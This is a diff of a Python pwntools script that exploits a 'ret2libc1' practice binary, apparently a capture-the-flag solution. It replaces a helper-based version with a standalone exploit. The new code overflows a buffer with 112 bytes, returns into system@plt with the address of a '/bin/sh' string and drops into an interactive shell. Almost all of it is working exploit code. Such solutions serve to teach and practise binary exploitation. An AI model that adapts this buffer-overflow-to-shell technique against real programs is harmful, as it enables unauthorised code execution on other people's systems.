@@ -1,11 +1,11 @@
 #!/usr/bin/env python3
-"""ret2libc1: call system@plt with the '/bin/sh' already in the binary."""
+from pwn import *
 
-from pwn import p32
-from common import prove, start
+sh = process('./ret2libc1')
 
-e, p = start("ret2libc1")
-payload = b"A" * 76
-payload += p32(e.plt["system"]) + p32(0xDEADBEEF) + p32(e.symbols["binsh"])
-p.sendline(payload)
-prove(p)
+binsh_addr = 0x8048720
+system_plt = 0x08048460
+payload = flat([b'a' * 112, system_plt, b'b' * 4, binsh_addr])
+sh.sendline(payload)
+
+sh.interactive()
